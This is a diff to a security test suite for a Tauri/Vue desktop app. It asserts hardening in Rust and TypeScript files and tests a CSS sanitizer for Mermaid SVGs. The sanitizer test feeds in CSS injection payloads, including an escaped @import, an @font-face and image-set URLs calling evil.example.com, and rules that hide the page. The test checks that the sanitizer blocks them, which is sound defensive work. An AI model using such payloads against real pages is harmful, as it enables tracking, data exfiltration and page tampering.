@@ -149,4 +149,59 @@ test('Round-5 UI security hardening invariants across Vue components, stores, an
   const libRs = fs.readFileSync(path.join(uiRoot, 'src-tauri/src/lib.rs'), 'utf8');
   assert.ok(libRs.includes('.on_navigation('));
   assert.ok(libRs.includes('is_allowed_webview_navigation'));
+  // UI-R6-M3: loopback origins gated behind #[cfg(debug_assertions)]
+  assert.ok(libRs.includes('#[cfg(debug_assertions)]'));
+
+  // UI-R6-M2: AeCanvasMermaidBody intercepts SVG <a> clicks
+  assert.ok(canvasMmd.includes('function handleSvgLinkClick('));
+  assert.ok(canvasMmd.includes('@click="handleSvgLinkClick"'));
+
+  // UI-R6-M2: mermaidRenderer locks themeCSS & htmlLabels in `secure` and enforces SVG namespace
+  const mmdRenderer = fs.readFileSync(path.join(uiRoot, 'src/utils/mermaidRenderer.ts'), 'utf8');
+  assert.ok(mmdRenderer.includes("'themeCSS'"));
+  assert.ok(mmdRenderer.includes("'htmlLabels'"));
+  assert.ok(mmdRenderer.includes("const SVG_NS = 'http://www.w3.org/2000/svg'"));
+
+  // UI-R6-L1: private_http.rs streams chunks with cap, uses custom DNS resolver, and has no reqwest::Client::new fallback
+  const privateHttpRs = fs.readFileSync(
+    path.join(uiRoot, 'src-tauri/src/private_http.rs'),
+    'utf8'
+  );
+  assert.ok(privateHttpRs.includes('.chunk()'));
+  assert.ok(!privateHttpRs.includes('reqwest::Client::new()'));
+  assert.ok(privateHttpRs.includes('impl Resolve for PrivateHttpSafeDnsResolver'));
+});
+
+test('UI-R6-M2: sanitizeSvgCss blocks backslash escapes, image-set, @font-face, and global document selectors', () => {
+  const maliciousCss = [
+    '@\\69mport "https://evil.example.com/a.css";',
+    '@font-face { font-family: exfil; src: url("https://evil.example.com/font.woff2"); }',
+    'body { display: none !important; }',
+    'html, :root { --ae-bg-canvas: red; }',
+    '* { visibility: hidden; }',
+    '.a { background: u\\72 l("https://evil.example.com/pixel.png"); }',
+    '.b { background-image: image-set("https://evil.example.com/i.png" 1x); }',
+    '.c { background-image: -webkit-image-set(url("https://evil.example.com/w.png") 1x); }',
+    '#ae-mmd-1 .node rect { fill: #1b2234; marker-end: url(#arrow-safe); }',
+  ].join('\n');
+
+  const out = sanitizeSvgCss(maliciousCss);
+  for (const forbidden of [
+    'evil.example.com',
+    '@import',
+    '@font-face',
+    'image-set',
+    'body',
+    'html',
+    ':root',
+    'visibility: hidden',
+    '\\',
+  ]) {
+    assert.ok(
+      !out.toLowerCase().includes(forbidden.toLowerCase()),
+      `sanitizeSvgCss leaked forbidden pattern ${forbidden}: ${out}`
+    );
+  }
+  assert.ok(out.includes('#ae-mmd-1 .node rect'));
+  assert.ok(out.includes('url(#arrow-safe)'));
 });
